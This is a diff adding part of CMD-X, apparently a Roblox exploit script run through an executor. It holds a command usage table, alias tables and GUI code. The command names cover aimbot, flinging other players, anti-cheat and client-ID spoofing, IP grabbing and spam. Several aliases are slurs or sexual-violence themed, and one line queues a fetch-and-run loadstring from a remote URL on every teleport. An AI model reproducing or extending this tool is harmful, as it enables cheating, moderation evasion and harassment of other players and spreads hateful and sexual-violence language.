+	["gotoclass"] = "(class)",
+	["testaudio"] = "(id)",
+	["directjoin"] = "(placeid / this) (guid)",
+	["tabs"] = "(on / off)",
+	["changetab"] = "(1 - 9) (cmd)",
+	["debugging"] = "(on / off)",
+	["runafter"] = "(on / off)",
+	["removeinchar"] = "(part)",
+	["teleportstring"] = "(cb / copy)",
+	["friend"] = "(plr / all)",
+	["autorejoin"] = "(on / off)",
+	["onjoin"] = "(cmd) (\"plr\" / args)",
+	["onleave"] = "(cmd) (\"plr\" / args)",
+	["freegotobp"] = "(num) (num) (num)",
+	["gotobppart"] = "(part)",
+	["freegoto"] = "(num) (num) (num)",
+	["gotobpclass"] = "(class)",
+	["anticheat"] = "(var)",
+	["unfriend"] = "(plr / all)",
+	["freecamgoto"] = "(plr)",
+	["freecamfreegoto"] = "(num) (num) (num)",
+	["freecamgotopart"] = "(part)",
+	["audiotp"] = "(num)",
+	["loadbpppos"] = "(name)",
+	["play"] = "(id)",
+	["vfreegoto"] = "(num) (num) (num)",
+	["vgotopart"] = "(name)",
+	["vgotoclass"] = "(name)",
+	["vloadpos"] = "(name)",
+	["freecamloadpos"] = "(name)",
+	["backpackplay"] = "(plr)",
+	["unbackpackplay"] = "(plr)",
+	["migratesaves"] = "(file)",
+	["loopfling"] = "(plr)",
+	["appearanceidpublic"] = "(plr)",
+	["appearanceidprivate"] = "(plr)",
+	["nilgoto"] = "(plr)",
+	["nilfreegoto"] = "(num) (num) (num)",
+	["nilgotopart"] = "(part)",
+	["nilgotoclass"] = "(class)",
+	["removeinworkspace"] = "(part)",
+	["destroyheight"] = "(num)",
+	["spectatepart"] = "(part)",
+	["multispam"] = "(str) (comma as a separator) (str)",
+	["logspam"] = "(str)",
+	["logchat"] = "(str)",
+	["hd"] = "(str)",
+	["colourbubbles"] = "(bgx | bgy | bgz) (tx | ty | tz)",
+	["kohls"] = "(str)",
+	["transparentbubbles"] = "(num)",
+	["robloxfromdiscordid"] = "(discid)",
+	["noshow"] = "(on/off)",
+	["reverse"] = "(num)",
+	["maxslopeangle"] = "(num)",
+	["permmaxslopeangle"] = "(num)",
+	["badgesnipe"] = "(user)",
+	["viewserver"] = "(placeid/this) (guid)",
+	["servers"] = "(placeid/this)",
+	["chatprivacy"] = "(AllUsers/NoOne/Friends)",
+	["chatprivacypublic"] = "(plr)",
+	["chatprivacyprivate"] = "(plr)",
+	["cameraoffset"] = "(num1 | num2 | num3)",
+	["removecmd"] = "(cmd)",
+	["spoofgrouprole"] = "(role)",
+	["chaos"] = "(num)",
+	["parttracers"] = "(name / class) (item)",
+	["lookat"] = "(plr)",
+	["spoofclientid"] = "(str)",
+	["xboxtagpublic"] = "(plr)",
+	["xboxtagprivate"] = "(plr)",
+	["followedintopublic"] = "(plr)",
+	["followedintoprivate"] = "(plr)",
+	["replicateanim"] = "(id) (speed)",
+	["replicateanimspeed"] = "(speed)",
+	["spooffps"] = "(num)",
+	["spoofping"] = "(num)",
+	["spoofmemory"] = "(num)",
+	["alias"] = "(new_name) (cmd)",
+	["clicktplimit"] = "(num)"
+}
+CMDS.aliases = {
+	["8ballpu"] = "eightballpu",
+	["8ballpr"] = "eightballpr",
+	["fjoin"] = "friendjoin",
+	["cmds"] = "commands",
+	["help"] = "commands",
+	["settings"] = "config",
+	["adv"] = "advertise",
+	["unadv"] = "unadvertise",
+	["ver"] = "version",
+	["v"] = "version",
+	["ws"] = "walkspeed",
+	["dws"] = "defaultwalkspeed",
+	["jp"] = "jumppower",
+	["djp"] = "defaultjumppower",
+	["hh"] = "hipheight",
+	["dhh"] = "defaulthipheight",
+	["grav"] = "gravity",
+	["dgrav"] = "defaultgravity",
+	["bpws"] = "bodypositionwalkspeed",
+	["decapitate"] = "halve",
+	["rhands"] = "removehands",
+	["rfeet"] = "removefeet",
+	["rlleg"] = "removeleftleg",
+	["rrleg"] = "removerightleg",
+	["rlarm"] = "removeleftarm",
+	["rrarm"] = "removerightarm",
+	["rarms"] = "removearms",
+	["rlegs"] = "removelegs",
+	["rlimbs"] = "removelimbs",
+	["ranim"] = "removeanim",
+	["reanim"] = "restoreanim",
+	--["rshirt"] = "removeshirt",
+	--["rtshirt"] = "removetshirt",
+	--["rpants"] = "removepants",
+	--["naked"] = "removeclothes",
+	--["rclothes"] = "removeclothes",
+	["rhatsmesh"] = "removehatsmesh",
+	["rhm"] = "removehatsmesh",
+	["rgearmesh"] = "removegearmesh",
+	["rgm"] = "removegearmesh",
+	["rtoolmesh"] = "removegearmesh",
+	["rtm"] = "removegearmesh",
+	["removetoolmesh"] = "removegearmesh",
+	["droptools"] = "dropgears",
+	["rface"] = "removeface",
+	["rhats"] = "removehats",
+	["rhdm"] = "rheadmesh",
+	["equipall"] = "equip",
+	["duoflip"] = "doubleflip",
+	["unduoflip"] = "undoubleflip",
+	["stick"] = "glue",
+	["unstick"] = "unglue",
+	["juicewrld"] = "seizure",
+	["unjuicewrld"] = "unseizure",
+	["invisfling"] = "invisiblefling",
+	["ifling"] = "invisiblefling",
+	["ffling"] = "freefling",
+	["cfling"] = "cleanfling",
+	["stutter"] = "lag",
+	["unstutter"] = "unlag",
+	["weak"] = "weaken",
+	["strong"] = "strengthen",
+	["		"] = "noresult",
+	["  "] = "noresult",
+	["unstrong"] = "unweak",
+	["buna"] = "bringunanchored",
+	["luna"] = "listunanchored",
+	["anim"] = "animation",
+	["unanim"] = "unanimation",
+	["unspas"] = "uninsane",
+	["mashdance"] = "monstermash",
+	["stun"] = "ragdoll",
+	["unstun"] = "unragdoll",
+	["beybladeletitrip"] = "spin",
+	["facerape"] = "facefuck",
+	["unfacerape"] = "unfacefuck",
+	["facerapeanim"] = "facefuckanim",
+	["unfacerapeanim"] = "unfacefuckanim",
+	["ride"] = "piggyback",
+	["unride"] = "unpiggyback",
+	["rape"] = "fuck",
+	["unrape"] = "unfuck",
+	["stalk"] = "follow",
+	["unstalk"] = "unfollow",
+	["oldrblx"] = "oldroblox",
+	["sg"] = "savegame",
+	["bt"] = "btools",
+	["f3x"] = "fex",
+	["sspy"] = "remotespy",
+	["reffects"] = "removeeffects",
+	["rseats"] = "removeseats",
+	["rls"] = "removelocalscripts",
+	["x"] = "xray",
+	["unx"] = "unxray",
+	["lws"] = "lockws",
+	["uws"] = "unlockws",
+	["time14"] = "day",
+	["time0"] = "night",
+	["rsky"] = "removesky",
+	["relighting"] = "restorelighting",
+	["recamera"] = "restorecamera",
+	["riw"] = "removeinviswalls",
+	["placeinfo"] = "gameinfo",
+	["calc"] = "math",
+	["calculate"] = "math",
+	["killgui"] = "fuckoff",
+	["message"] = "messagebox",
+	["msg"] = "messagebox",
+	["fe"] = "filtering",
+	["placeid"] = "gameid",
+	["esl"] = "enableshiftlock",
+	["camunlock"] = "maxcamunlock",
+	["pos"] = "position",
+	["audioid"] = "audiolog",
+	["spiderman"] = "grapple",
+	["unspiderman"] = "ungrapple",
+	["afk"] = "antiafk",
+	["bhop"] = "bunnyhop",
+	["unbhop"] = "unbunnyhop",
+	["invis"] = "invisible",
+	["seat"] = "sit",
+	["seatwalk"] = "sitwalk",
+	["anchored"] = "freeze",
+	["unfreeze"] = "thaw",
+	["unanchored"] = "thaw",
+	["to"] = "goto",
+	["tp"] = "goto",
+	["moveto"] = "walkto",
+	["unmoveto"] = "unwalkto",
+	["movetopos"] = "walktopos",
+	["movetopart"] = "walktopart",
+	["movetoclass"] = "walktoclass",
+	["re"] = "refresh",
+	["r"] = "reset",
+	["spos"] = "savepos",
+	["lpos"] = "loadpos",
+	["pf"] = "platform",
+	["unpf"] = "unplatform",
+	["ctrltp"] = "clicktp",
+	["ij"] = "infjump",
+	["unij"] = "uninfjump",
+	["vfly"] = "vehiclefly",
+	["fs"] = "flyspeed",
+	["rj"] = "rejoin",
+	["place"] = "game",
+	["breach"] = "boxreach",
+	["nc"] = "noclip",
+	["brightness"] = "light",
+	["unbrightness"] = "unlight",
+	["ab"] = "aimbot",
+	["unab"] = "unaimbot",
+	["wlf"] = "whitelistfriends",
+	["unwlf"] = "unwhitelistfriends",
+	["wl"] = "whitelist",
+	["unwl"] = "unwhitelist",
+	["swl"] = "showwhitelist",
+	["view"] = "spectate",
+	["unview"] = "unspectate",
+	["rsaves"] = "resetsaves",
+	["ssaves"] = "savesaves",
+	["agepr"] = "ageprivate",
+	["agepu"] = "agepublic",
+	["idpr"] = "idprivate",
+	["idpu"] = "idpublic",
+	["vrpr"] = "vrprivate",
+	["vrpu"] = "vrpublic",
+	["profile"] = "profileinfo",
+	["closeprofile"] = "closeprofileinfo",
+	["asciinazi"] = "nazispam",
+	["unasciinazi"] = "unnazispam",
+	["s"] = "spam",
+	["uns"] = "unspam",
+	["ss"] = "spamspeed",
+	["dicepu"] = "dicepublic",
+	["dicepr"] = "diceprivate",
+	["numberpu"] = "numberpublic",
+	["numberpr"] = "numberprivate",
+	["pluginload"] = "plugin",
+	["p_"] = "plugin",
+	["clickdel"] = "clickdelete",
+	["unclickdel"] = "unclickdelete",
+	["rforces"] = "removeforces",
+	["lowgraphics"] = "antilag",
+	["clr"] = "clear",
+	["rterrain"] = "removeterrain",
+	["outputl"] = "outputlarger",
+	["dpos"] = "deletepos",
+	["cpos"] = "clearpos",
+	["swim"] = "swimwalk",
+	["iqsize"] = "iq",
+	["freach"] = "freereach",
+	["toolhat"] = "gearhat",
+	["bp"] = "bypass",
+	["unbp"] = "unbypass",
+	["e"] = "emote",
+	["cf"] = "chatframe",
+	["fbc"] = "forcebubblechat",
+	["unfbc"] = "unforcebubblechat",
+	["iesp"] = "itemesp",
+	["uniesp"] = "unitemesp",
+	["sd"] = "saydiscord",
+	["rcbp"] = "removecustombodyparts",
+	["rcustombp"] = "removecustombodyparts",
+	["spas"] = "insane",
+	["ad"] = "admindetect",
+	["hidenames"] = "streamermode",
+	["pfs"] = "permflyspeed",
+	["loopto"] = "loopgoto",
+	["looptp"] = "loopgoto",
+	["unloopto"] = "unloopgoto",
+	["unlooptp"] = "unloopgoto",
+	["dupetools"] = "dupegears",
+	["pws"] = "permwalkspeed",
+	["pjp"] = "permjumppower",
+	["phh"] = "permhipheight",
+	["pgrav"] = "permgravity",
+	["tobp"] = "gotobp",
+	["tpbp"] = "gotobp",
+	["vto"] = "vgoto",
+	["vtp"] = "vgoto",
+	["cs"] = "changestyle",
+	["ch"] = "chat",
+	["tcfly"] = "toggleconfly",
+	["tc"] = "trollchat",
+	["unbpws"] = "unbodypositionwalkspeed",
+	["rgears"] = "removegears",
+	["removetools"] = "removegears",
+	["rtools"] = "removegears",
+	["unctrltp"] = "unclicktp",
+	["unswim"] = "unswimwalk",
+	["pstalker"] = "playerstalker",
+	["c"] = "clip",
+	["unnoclip"] = "clip",
+	["orb"] = "orbit",
+	["corb"] = "closeorbit",
+	["unorb"] = "unorbit",
+	["uncloseorbit"] = "unorbit",
+	["uncorb"] = "unorbit",
+	["cbring"] = "clientbring",
+	["uncbring"] = "unclientbring",
+	["script"] = "using",
+	["iuse"] = "using",
+	["jdpr"] = "joindateprivate",
+	["jdpu"] = "joindatepublic",
+	["pp"] = "ppsize",
+	["gay"] = "gaysize",
+	["match"] = "matchmake",
+	["gtools"] = "grabtools",
+	["ungtools"] = "ungrabtools",
+	["rfe"] = "respectfiltering",
+	["rfog"] = "removefog",
+	["cfreeze"] = "clientfreeze",
+	["uncfreeze"] = "unclientfreeze",
+	["redead"] = "refreshdead",
+	["unredead"] = "unrefreshdead",
+	["ip"] = "grabip",
+	["massjd"] = "massjoindate",
+	["savegears"] = "savetools",
+	["sgears"] = "savetools",
+	["stools"] = "savetools",
+	["loadgears"] = "loadtools",
+	["lgears"] = "loadtools",
+	["ltools"] = "loadtools",
+	["async"] = "animsync",
+	["unasync"] = "unanimsync",
+	["pss"] = "permspamspeed",
+	["wlogs"] = "whisperlogs",
+	["plogs"] = "playerlogs",
+	["rjdiff"] = "rejoindiff",
+	["rjd"] = "rejoindiff",
+	["ssnipe"] = "streamsnipe",
+	["gtime"] = "gametime",
+	["ts"] = "truesight",
+	["unts"] = "untruesight",
+	["topart"] = "gotopart",
+	["cbpart"] = "clientbringpart",
+	["cdpart"] = "clientdeletepart",
+	["bbsize"] = "boobsize",
+	["tospawn"] = "gotospawn",
+	["sens"] = "mousesensitivity",
+	["vol"] = "volume",
+	["fc"] = "freecam",
+	["unfc"] = "unfreecam",
+	["viewpack"] = "backpack",
+	["pesp"] = "partesp",
+	["unpesp"] = "unpartesp",
+	["emotespeed"] = "animspeed",
+	["rappublic"] = "rappu",
+	["rapprivate"] = "rappr",
+	["runa"] = "removeunanchored",
+	["reet"] = "retard",
+	["unreet"] = "unretard",
+	["nocmds"] = "nocommands",
+	["yescmds"] = "yescommands",
+	["bpplay"] = "backpackplay",
+	["unbpplay"] = "unbackpackplay",
+	["420"] = "weed",
+	["gts"] = "guitruesight",
+	["ungts"] = "unguitruesight",
+	["fcs"] = "freecamspeed",
+	["pfcs"] = "permfreecamspeed",
+	["nobgs"] = "nobillboardguis",
+	["yesbgs"] = "yesbillboardguis",
+	["grip"] = "grippos",
+	["shiftws"] = "shiftwalkspeed",
+	["unshiftws"] = "unshiftwalkspeed",
+	["animsteal"] = "animationsteal",
+	["animrob"] = "animationsteal",
+	["asteal"] = "animationsteal",
+	["unanimsteal"] = "unanimationsteal",
+	["unanimrob"] = "unanimationsteal",
+	["unasteal"] = "unanimationsteal",
+	["nohurtol"] = "nohurtoverlay",
+	["yeshurtol"] = "yeshurtoverlay",
+	["tofreecam"] = "gotofreecam",
+	["gotofc"] = "gotofreecam",
+	["tofc"] = "gotofreecam",
+	["relocalscripts"] = "restorelocalscripts",
+	["rels"] = "restorelocalscripts",
+	["rcnt"] = "removecustomnametag",
+	["dof"] = "depth",
+	["undof"] = "undepth",
+	["cmode"] = "cinematic",
+	["uncmode"] = "uncinematic",
+	["atm"] = "atmosphere",
+	["unatm"] = "unatmosphere",
+	["fact"] = "funfact",
+	["afling"] = "antifling",
+	["noclipothers"] = "antifling",
+	["?"] = "cmdinfo",
+	["simrad"] = "simulationradius",
+	["guna"] = "grabunanchored",
+	["cuna"] = "clearunanchored",
+	["suna"] = "spinunanchored",
+	["unsuna"] = "unspinunanchored",
+	["rcmd"] = "randomcmd",
+	["reintro"] = "replayintro",
+	["firetouches"] = "touchinterests",
+	["firetouch"] = "singletouchinterest",
+	["fireclicks"] = "clickdetectors",
+	["fireclick"] = "singleclickdetector",
+	["toclass"] = "gotoclass",
+	["paudios"] = "playingaudios",
+	["taudio"] = "testaudio",
+	["stopdupetools"] = "stopdupegears",
+	["dirjoin"] = "directjoin",
+	["synctime"] = "irltime",
+	["ctab"] = "changetab",
+	["debugmode"] = "debugging",
+	["rinchar"] = "removeinchar",
+	["sbuna"] = "setbackunanchored",
+	["cmutel"] = "cutmuteloop",
+	["smute"] = "supermute",
+	["unsmute"] = "unsupermute",
+	["rqtver"] = "robloxqtversion",
+	["tpstring"] = "teleportstring",
+	["copyoutputl"] = "copyoutputlarger",
+	["fr"] = "friend",
+	["autorj"] = "autorejoin",
+	["freetpbp"] = "freegotobp",
+	["freetobp"] = "freegotobp",
+	["tpbppart"] = "gotobppart",
+	["tobppart"] = "gotobppart",
+	["tpbpspawn"] = "gotobpspawn",
+	["tobpspawn"] = "gotobpspawn",
+	["freetp"] = "freegoto",
+	["freeto"] = "freegoto",
+	["bbmd"] = "billboardmaxdistance",
+	["unbbmd"] = "unbillboardmaxdistance",
+	["bbts"] = "billboardtruesight",
+	["unbbts"] = "unbillboardtruesight",
+	["sgts"] = "surfaceguitruesight",
+	["unsgts"] = "unsurfaceguitruesight",
+	["cdms"] = "clickdetectormaxdistance",
+	["uncdms"] = "unclickdetectormaxdistance",
+	["tobpclass"] = "gotobpclass",
+	["tpbpclass"] = "gotobpclass",
+	["ac"] = "anticheat",
+	["acs"] = "anticheats",
+	["unfr"] = "unfriend",
+	["cutbploop"] = "cutbackpackplayloop",
+	["fcgoto"] = "freecamgoto",
+	["fcto"] = "freecamgoto",
+	["fctp"] = "freecamgoto",
+	["vnc"] = "vnoclip",
+	["vc"] = "vclip",
+	["fcfreegoto"] = "freecamfreegoto",
+	["fcfreeto"] = "freecamfreegoto",
+	["fcfreetp"] = "freecamfreegoto",
+	["fcgotopart"] = "freecamgotopart",
+	["fctopart"] = "freecamgotopart",
+	["fctppart"] = "freecamgotopart",
+	["atp"] = "audiotp",
+	["mem"] = "memory",
+	["uncfling"] = "uncleanfling",
+	["aplay"] = "play",
+	["attts"] = "attachmenttruesight",
+	["unattts"] = "unattachmenttruesight",
+	["autopf"] = "autoplatform",
+	["unautopf"] = "unautoplatform",
+	["`"] = "quickexit",
+	["quit"] = "quickexit",
+	["vfreeto"] = "vfreegoto",
+	["vfreetp"] = "vfreegoto",
+	["vtopart"] = "vgotopart",
+	["vtppart"] = "vgotopart",
+	["vtoclass"] = "vgotoclass",
+	["vtpclass"] = "vgotoclass",
+	["rver"] = "robloxversion",
+	["fcloadpos"] = "freecamloadpos",
+	["rjre"] = "rejoinrefresh",
+	["bpp"] = "backpackplay",
+	["unbpp"] = "unbackpackplay",
+	["msaves"] = "migratesaves",
+	["rguipos"] = "resetguipos",
+	["lfling"] = "loopfling",
+	["unlfling"] = "unloopfling",
+	["flighting"] = "futurelighting",
+	["unflighting"] = "unfuturelighting",
+	["rlefthand"] = "removelefthand",
+	["rlhand"] = "removelefthand",
+	["rrighthand"] = "removerighthand",
+	["rrhand"] = "removerighthand",
+	["rleftfoot"] = "removeleftfoot",
+	["rlfoot"] = "removeleftfoot",
+	["rrightfoot"] = "removerightfoot",
+	["rrfoot"] = "removerightfoot",
+	["rrightlowerarm"] = "removerightlowerarm",
+	["rrlarm"] = "removerightlowerarm",
+	["rleftlowerarm"] = "removeleftlowerarm",
+	["rllarm"] = "removeleftlowerarm",
+	["rrightlowerleg"] = "removerightlowerleg",
+	["rrlleg"] = "removerightlowerleg",
+	["rleftlowerleg"] = "removeleftlowerleg",
+	["rllleg"] = "removeleftlowerleg",
+	["aidpu"] = "appearanceidpublic",
+	["aidpr"] = "appearanceidprivate",
+	["niltp"] = "nilgoto",
+	["nilto"] = "nilgoto",
+	["nilfreetp"] = "nilfreegoto",
+	["nilfreeto"] = "nilfreegoto",
+	["niltopart"] = "nilgotopart",
+	["niltppart"] = "nilgotopart",
+	["niltoclass"] = "nilgotoclass",
+	["niltpclass"] = "nilgotoclass",
+	["rinworkspace"] = "removeinworkspace",
+	["rinnil"] = "removeinnil",
+	["dheight"] = "destroyheight",
+	["nesp"] = "nameesp",
+	["unnesp"] = "unnameesp",
+	["viewpart"] = "spectatepart",
+	["rje"] = "rejoinexecute",
+	["ms"] = "multispam",
+	["ls"] = "logspam",
+	["unls"] = "unlogspam",
+	["lch"] = "logchat",
+	["rroot"] = "removeroot",
+	["rjree"] = "rejoinrefreshexecute",
+	["noragdoll"] = "nofall",
+	["antifall"] = "nofall",
+	["antiragdoll"] = "nofall",
+	["yesragdoll"] = "yesfall",
+	["unantifall"] = "yesfall",
+	["unantiragdoll"] = "yesfall",
+	["noragdollbp"] = "nofallbp",
+	["antifallbp"] = "nofallbp",
+	["antiragdollbp"] = "nofallbp",
+	["yesragdollbp"] = "yesfallbp",
+	["unantifallbp"] = "yesfallbp",
+	["unantiragdollbp"] = "yesfallbp",
+	["fixbc"] = "fixbubblechat",
+	["bcfix"] = "fixbubblechat",
+	["unfixbc"] = "unfixbubblechat",
+	["bcunfix"] = "unfixbubblechat",
+	["dbubbles"] = "darkbubbles",
+	["lbubbles"] = "undarkbubbles",
+	["c_"] = "combo",
+	["c_s"] = "combos",
+	["c_new"] = "combonew",
+	["c_del"] = "combodel",
+	["c_clr"] = "combosclr",
+	["c_sclear"] = "combosclr",
+	["ks"] = "kohls",
+	["cidpu"] = "creatoridpublic",
+	["cidpr"] = "creatoridprivate",
+	["cid"] = "creatorid",
+	["transbubbles"] = "transparentbubbles",
+	["untransbubbles"] = "untransparentbubbles",
+	["dsl"] = "disableshiftlock",
+	["rfromdiscid"] = "robloxfromdiscordid",
+	["nilccmds"] = "nilchatcmds",
+	["unnilccmds"] = "unnilchatcmds",
+	["stats"] = "statistics",
+	["susers"] = "scriptusers",
+	["maxsl"] = "maxslopeangle",
+	["permmaxsl"] = "permmaxslopeangle",
+	["dmaxsl"] = "defaultmaxslopeangle",
+	["bsnipe"] = "badgesnipe",
+	["cprivpu"] = "chatprivacypublic",
+	["cprivpr"] = "chatprivacyprivate",
+	["cpriv"] = "chatprivacy",
+	["masscpriv"] = "masschatprivacy",
+	["camoffset"] = "cameraoffset",
+	["norot"] = "norotate",
+	["yesrot"] = "yesrotate",
+	["autorun"] = "runafter",
+	["nomsgs"] = "nomessages",
+	["yesmsgs"] = "yesmessages",
+	["rcmd"] = "removecmd",
+	["spoofgr"] = "spoofgrouprole",
+	["unspoofgr"] = "unspoofgrouprole",
+	["nogametp"] = "nogameteleport",
+	["nogtp"] = "nogameteleport",
+	["yesgametp"] = "yesgameteleport",
+	["yesgtp"] = "yesgameteleport",
+	["ptracers"] = "parttracers",
+	["unptracers"] = "unparttracers",
+	["spoofclid"] = "spoofclientid",
+	["rspoofclid"] = "randomspoofclientid",
+	["unspoofclid"] = "unspoofclientid",
+	["clnh"] = "cleanhats",
+	["xbtagpu"] = "xboxtagpublic",
+	["xbtagpr"] = "xboxtagprivate",
+	["massxbtag"] = "massxboxtag",
+	["followedintopu"] = "followedintopublic",
+	["followedintopr"] = "followedintoprivate",
+	["repanim"] = "replicateanim",
+	["repanimspeed"] = "replicateanimspeed",
+	["speed"] = "walkspeed",
+	["clearchar"] = "clearcharacter",
+	["antiwafk"] = "antiwindowafk",
+	["wafk"] = "antiwindowafk",
+	["unantiwafk"] = "unantiwindowafk",
+	["unwafk"] = "unantiwindowafk",
+	["cord"] = "discord",
+	["serverhop"] = "rejoindiff",
+	["ctrltplimit"] = "clicktplimit",
+	["ctp"] = "clicktp",
+	["unctp"] = "unclicktp",
+	["ctplimit"] = "clicktplimit",
+	["unctplimit"] = "unclicktplimit",
+	["ctrltplimit"] = "clicktplimit",
+	["unctrltplimit"] = "unclicktplimit",
+	["headsit"] = "piggyback",
+}
+
+local function suggestions_update()
+	CMDS.suggestions = {}
+	aliases = aliases or {}
+
+	for alias, command in pairs(aliases) do
+		CMDS.aliases[alias] = command
+	end
+
+	for alias in pairs(CMDS.aliases) do
+		for alias_idx = 1, string.len(alias) do
+			CMDS.suggestions[alias:sub(1, alias_idx)] = alias
+		end
+	end
+
+	for command in pairs(CMDS.commands) do
+		for command_idx = 1, string.len(command) do
+			CMDS.suggestions[command:sub(1, command_idx)] = command
+		end
+	end
+
+	for command in pairs(CMDS.commands) do
+		CMDS.suggestions[command] = command
+	end
+
+	for alias, command in pairs(CMDS.aliases) do
+		CMDS.suggestions[alias] = alias
+	end
+
+	for alias in pairs(CMDS.suggestions) do
+		if CMDS.aliases[alias] then
+			CMDS.suggestions[alias] = CMDS.aliases[alias]
+		end
+		if CMDS.commands[alias] then
+			CMDS.suggestions[alias] = alias
+		end
+	end
+end
+task.spawn(suggestions_update)
+
+if KeepCMDXOn and syn.queue_on_teleport then
+	syn.queue_on_teleport('loadstring(game:HttpGet("https://raw.githubusercontent.com/CMD-X/CMD-X/master/Source"))()')
+end
+
+rejoining = false
+function ifKicked()
+	cmdp.PlayerRemoving:Connect(function(p)
+		if rejoining == false and p == cmdlp then
+			game:GetService("TeleportService"):TeleportToPlaceInstance(game.PlaceId, game.JobId, cmdp)
+		end
+	end)
+end
+
+if ifKickedAuto then
+	ifKicked()
+end
+
+cmd.Changed:Connect(function()
+	if CMDS.aliases[cmd.Text] then
+		cmdsu.Text = cmd.Text
+	elseif CMDS.aliases[CMDS.suggestions[cmd.Text]] then
+		cmdsu.Text = CMDS.suggestions[cmd.Text]
+	elseif CMDS.suggestions[cmd.Text] then
+		cmdsu.Text = CMDS.suggestions[cmd.Text]
+	else
+		cmdsu.Text = ""
+	end
+end)
+
+cmd.FocusLost:Connect(function()
+	cmdsu.Text = ""
+end)
+
+cmduis.InputBegan:Connect(function()
+	if cmduis:IsKeyDown(Enum.KeyCode.RightShift) and cmd:IsFocused() and cmdsu.Text ~= "" then
+		cmd.Text = cmdsu.Text
+		cmd.CursorPosition = #cmd.Text+1
+	elseif cmduis:IsKeyDown(Enum.KeyCode.Tab) and cmd:IsFocused() and cmdsu.Text ~= "" then
+		local a = cmdsu.Text
+		game:GetService("RunService").RenderStepped:Wait()
+		cmd.Text = a.." "
+		cmd.CursorPosition = #cmd.Text+1
+	end
+end)
+
+local cmdsholder = Instance.new("Frame", getParent)
+local Cmdsearch = Instance.new("TextBox", getParent)
+local xoutofcmds = Instance.new("TextButton", getParent)
+local scrollholder = Instance.new("Frame", getParent)
+local Scrollingcmdi = Instance.new("ScrollingFrame", getParent)
+local Hovercmdi = Instance.new("Frame", getParent)
+local Hovertexti = Instance.new("TextLabel", getParent)
+
+cmdsholder.Name = "cmdsholder"
+cmdsholder.Parent = Unnamed
+cmdsholder.BackgroundColor3 = Color3.new(0.117647, 0.117647, 0.117647)
+cmdsholder.BorderSizePixel = 0
+cmdsholder.Position = UDim2.new(0.217357904, 0, 0.208845213, 0)
+cmdsholder.Size = UDim2.new(0, 424, 0, 294)
+createDrag(cmdsholder)
+cmdsholder.Active = true
+cmdsholder.Visible = false
+
+Cmdsearch.Name = "Cmdsearch"
+Cmdsearch.Parent = cmdsholder
+Cmdsearch.BackgroundColor3 = Color3.new(0.164706, 0.164706, 0.164706)
+Cmdsearch.BorderSizePixel = 0
+Cmdsearch.Position = UDim2.new(0.245283023, 0, 0.884353757, 0)
+Cmdsearch.Size = UDim2.new(0, 213, 0, 26)
+Cmdsearch.Font = Enum.Font.SourceSans
+Cmdsearch.PlaceholderText = "Search commands..."
+Cmdsearch.Text = ""
+Cmdsearch.TextColor3 = Color3.fromRGB(255, 255, 255)
+Cmdsearch.TextSize = 14
+
+xoutofcmds.Name = "xoutofcmds"
+xoutofcmds.Parent = cmdsholder
+xoutofcmds.BackgroundColor3 = Color3.new(1, 1, 1)
+xoutofcmds.BackgroundTransparency = 1
+xoutofcmds.Position = UDim2.new(0.948113203, 0, 0, 0)
+xoutofcmds.Size = UDim2.new(0, 22, 0, 22)
+xoutofcmds.Font = Enum.Font.GothamBold
+xoutofcmds.Text = "X"
+xoutofcmds.TextColor3 = Color3.new(1, 1, 1)
+xoutofcmds.TextSize = 20
+xoutofcmds.MouseButton1Down:Connect(function()
+	Scrollingcmdi:ClearAllChildren()
+	cmdsholder.Visible = false
+end)
+
+scrollholder.Name = "scrollholder"
+scrollholder.Parent = cmdsholder
+scrollholder.BackgroundColor3 = Color3.new(0.164706, 0.164706, 0.164706)
+scrollholder.BorderSizePixel = 0
+scrollholder.Position = UDim2.new(0.0306603778, 0, 0.0748299286, 0)
+scrollholder.Size = UDim2.new(0, 397, 0, 232)
+
+Scrollingcmdi.Name = "Scrollingcmdi"
+Scrollingcmdi.Parent = scrollholder
+Scrollingcmdi.BackgroundColor3 = Color3.new(0.164706, 0.164706, 0.164706)
+Scrollingcmdi.BorderColor3 = Color3.new(0.117647, 0.117647, 0.117647)
+Scrollingcmdi.BorderSizePixel = 0
+Scrollingcmdi.Position = UDim2.new(0.00986763742, 0, 0.102678575, 0)
+Scrollingcmdi.Size = UDim2.new(0, 389, 0, 204)
+Scrollingcmdi.ScrollBarThickness = 5
+
+Hovercmdi.Name = "Hovercmdi"
+Hovercmdi.Parent = scrollholder
+Hovercmdi.BackgroundColor3 = Color3.new(0.164706, 0.164706, 0.164706)
+Hovercmdi.BorderColor3 = Color3.new(0.117647, 0.117647, 0.117647)
+Hovercmdi.BorderSizePixel = 1
+Hovercmdi.ZIndex = 88
+Hovercmdi.Visible = false
+Hovercmdi.Size = UDim2.new(1.06325, 0, 0.1715, 0)
+Hovercmdi.Position = UDim2.new(-0.0321, 0, 1, Hovercmdi.AbsoluteSize.Y)
+
+Hovertexti.Name = "Hovertexti"
+Hovertexti.Parent = Hovercmdi
+Hovertexti.TextColor3 = Color3.new(255,255,255)
+Hovertexti.BackgroundTransparency = 1
+Hovertexti.BorderSizePixel = 0
+Hovertexti.Font = "SourceSansBold"
+Hovertexti.TextSize = 14
+Hovertexti.ZIndex = 89
+Hovertexti.Position = UDim2.new(.5,0,.5,0)
+
+function updatehovertext(text)
+	Hovertexti.Text = text
+end
+
+function CreateCMDLabel(num,name,aliases,func,usage)
+	local sf2 = Scrollingcmdi
+	if #sf2:GetChildren() >= 2546 then
+		sf2:ClearAllChildren()
+	end
+	local alls2 = 0
+	for _,v in pairs(sf2:GetChildren()) do
+		if v then
+			alls2 = v.Size.Y.Offset + alls2
+		end
+		if not v then
+			alls2 = 0
+		end
+	end
+	local tl2 = Instance.new('TextButton', sf2)
+	tl2.Name = name
+	tl2.ZIndex = 6
+	tl2.Text = num..string.rep(" ", 7 - (#tostring(num)-1)*3).."| "..name.." ("..aliases..")"
+	tl2.Size = UDim2.new(0,322,0,50)
+	tl2.BackgroundTransparency = 1
+	tl2.BorderSizePixel = 0
+	tl2.Font = "SourceSansBold"
+	tl2.Position = UDim2.new(-1,0,0,alls2)
+	tl2.TextTransparency = 1
+	tl2.TextScaled = false
+	tl2.TextSize = 14
+	tl2.TextWrapped = true
+	tl2.TextXAlignment = "Left"
+	tl2.TextYAlignment = "Top"
+	tl2.TextColor3 = Color3.fromRGB(255,255,255)
+	tl2.Size = UDim2.new(0,322,0,tl2.TextBounds.Y)
+	tl2.Position = UDim2.new(0,3,0,alls2)
+	tl2.MouseButton1Down:Connect(function()
+		cmd.Text = name.." "
+	end)
+	sf2.CanvasSize = UDim2.new(0,0,0,alls2+tl2.TextBounds.Y)
